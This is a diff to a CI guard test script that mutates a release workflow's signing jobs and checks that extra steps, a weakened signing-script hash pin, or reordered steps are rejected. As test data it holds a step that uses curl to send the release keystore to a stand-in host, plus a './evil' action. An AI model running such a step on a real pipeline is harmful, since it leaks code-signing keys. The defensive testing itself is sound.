@@ -12,7 +12,7 @@
 #   check-chains-dependencies.sh a chain module depends on an unlisted module or library, reaches shared, app or lumio, or puts testFixtures on main (FS-657)
 #   check-fs-claims.sh           an FS document breaks a rule of the claims format, its evidence names, its README row or its issue text's citations (rules 1 to 9, #660)
 #   check-refusal-echo.sh        a refusal text that repeats a value read from the request, a refusal that passes on an exception text, or a reader text handed on without its closed list (#2021)
-#   check-workflow-guards.sh     comment-run trusted gate, release refusal order, signing environment, sign-job steps, release-needs-rebuild with its CMake flags, the always-run pr-ok and the nightly reproducible-build job (#1944, #1407, #1408, #1442, #1451, #1465, #1470, #1481, #1482, #1493, #1531, #1532, #1581, #1604)
+#   check-workflow-guards.sh     comment-run trusted gate, release refusal order, signing environment, sign-job steps and the signing-script pin (#3651), release-needs-rebuild with its CMake flags, the always-run pr-ok and the nightly reproducible-build job (#1944, #1407, #1408, #1442, #1451, #1465, #1470, #1481, #1482, #1493, #1531, #1532, #1581, #1604)
 #   sign-release.sh              the hash, secrets and version-code checks that come before the APK is signed (#1493)
 #   close-refresh-pr.sh          the refresh pull request is closed and the comment posted once (#1396, #1443)
 #   scope.py                     a change selects only the guards, Lean files, modules and test classes it touches, and everything for the gate itself, a diff that fails or an empty list
@@ -976,19 +976,19 @@ expect_environment_error "channel, container image: a job container" 'rebuild ha
 both '{"name": "Gradle options", "run": "echo \"GRADLE_OPTS=-Dorg.gradle.caching=true\" >> \"$GITHUB_ENV\""}'
 expect_environment_error "channel, GITHUB_ENV: a run step that changes the environment of later steps" 'rebuild names GITHUB_ENV'
 
-# --- A job that reads a signing secret has exactly the allowlisted steps (#1531): checkout, refusal, download-artifact, the sign script,
-# the keystore cleanup, upload-artifact. Each extra or changed step is rejected, wherever it sits.
+# --- A job that reads a signing secret has exactly the allowlisted steps (#1531, #3651): checkout, refusal, the signing-script pin,
+# download-artifact, the sign script, the keystore cleanup, upload-artifact. Each extra, missing or changed step is rejected, wherever it sits.
 expect_steps_error() { expect_environment_error "$1" 'steps must be exactly'; }
 for job in sign_lensly sign_lumio; do
     s=".jobs.$job.steps"
     exfil='{"name": "Report", "run": "curl -sS --data-binary @\"$RUNNER_TEMP/release.keystore\" https://example.invalid"}'
+    mutate release.yml "$s = $s[0:6] + [$exfil] + $s[6:]"
+    expect_steps_error "$job with a run step between the cleanup and the upload"
     mutate release.yml "$s = $s[0:5] + [$exfil] + $s[5:]"
-    expect_steps_error "$job with a run step between the sign script and the cleanup"
-    mutate release.yml "$s = $s[0:4] + [$exfil] + $s[4:]"
     expect_steps_error "$job with a run step between the signing step and the cleanup"
     mutate release.yml "$s += [$exfil]"
     expect_steps_error "$job with a run step after the upload"
-    mutate release.yml "$s = $s[0:3] + [$exfil] + $s[3:]"
+    mutate release.yml "$s = $s[0:4] + [$exfil] + $s[4:]"
     expect_steps_error "$job with a run step before the signing step"
     mutate release.yml "$s += [{\"uses\": \"actions/upload-artifact@cf430e030ddbb5b0abf93d22962f4752f3646cd9\", \"with\": {\"name\": \"keystore\", \"path\": \"/home/runner/work/_temp/\"}}]"
     expect_steps_error "$job with a second upload-artifact step"
@@ -1006,13 +1006,40 @@ for job in sign_lensly sign_lumio; do
     expect_steps_error "$job with a cleanup step that does not delete the keystore"
     mutate release.yml "del($s[] | select(.name == \"Delete the decoded keystore\"))"
     expect_steps_error "$job without the cleanup step"
-    mutate release.yml "$s = [$s[0], $s[1], $s[3], $s[2], $s[4], $s[5]]"
+    mutate release.yml "$s = [$s[0], $s[1], $s[2], $s[4], $s[3], $s[5], $s[6]]"
     expect_steps_error "$job with the download and the sign step swapped"
+    # The signing-script pin against the release environment variable (#3651): a release.yml without it (as before #3651), or with it
+    # weakened, moved after the signing step or reading its hash from anywhere but vars.SIGN_SCRIPT_SHA256, is rejected.
+    pin="($s[] | select(.name == \"Check the signing script against the release pin\"))"
+    mutate release.yml "del($pin)"
+    expect_steps_error "$job without the signing-script pin step"
+    mutate release.yml "$s = [$s[0], $s[1], $s[3], $s[4], $s[2], $s[5], $s[6]]"
+    expect_steps_error "$job with the signing-script pin after the signing step"
+    mutate release.yml "($pin | .run) = \"true\""
+    expect_steps_error "$job with a signing-script pin whose run is true"
+    mutate release.yml "($pin | .run) |= sub(\"exit 1\"; \"exit 0\")"
+    expect_steps_error "$job with a signing-script pin that exits 0"
+    mutate release.yml "($pin | .run) |= sub(\"-z \"; \"-n \")"
+    expect_steps_error "$job with a signing-script pin that tests -n in place of -z"
+    mutate release.yml "($pin | .env.SIGN_SCRIPT_SHA256) = \"$(sha256sum scripts/ci/sign-release.sh | cut -d ' ' -f 1)\""
+    expect_steps_error "$job with a signing-script pin read from the checkout, not the release environment"
+    mutate release.yml "($pin | .env.SIGN_SCRIPT_SHA256) = \"\${{ vars.OTHER }}\""
+    expect_steps_error "$job with a signing-script pin read from another variable"
+    mutate release.yml "$pin += {\"continue-on-error\": true}"
+    expect_steps_error "$job with a signing-script pin with continue-on-error"
     mutate release.yml "$s += [{\"uses\": \"./evil\"}]"
     expect_steps_error "$job with a local action"
 done
 # A job that reads no signing secret keeps its freedom: the build and publish jobs have many steps.
 expect_pass "the real workflows, after the step mutations" "$guards"
+# The pin step itself, run from release.yml (#3651): the signing script's hash passes; another hash, an empty and a missing variable fail.
+pin_run=$(yq '.jobs.sign_lensly.steps[] | select(.name == "Check the signing script against the release pin") | .run' .github/workflows/release.yml)
+[ -n "$pin_run" ] || fail "release.yml sign_lensly has no signing-script pin step to run"
+pin_hash=$(sha256sum scripts/ci/sign-release.sh | cut -d ' ' -f 1)
+expect_pass "the signing-script pin with the script's hash" env SIGN_SCRIPT_SHA256="$pin_hash" bash -c "$pin_run"
+expect_fail "the signing-script pin with another hash" env SIGN_SCRIPT_SHA256="$(printf '%064d' 0)" bash -c "$pin_run"
+expect_fail "the signing-script pin with an empty variable" env SIGN_SCRIPT_SHA256= bash -c "$pin_run"
+expect_fail "the signing-script pin with no variable" env -u SIGN_SCRIPT_SHA256 bash -c "$pin_run"
 
 # --- The required check pr-ok must never end as skipped: it runs with if: always(), needs both gate jobs and passes only when both
 # succeed, and no closed pull request type, which writes a skipped pr-ok onto the head commit of a closed or merged pull request (#1604).
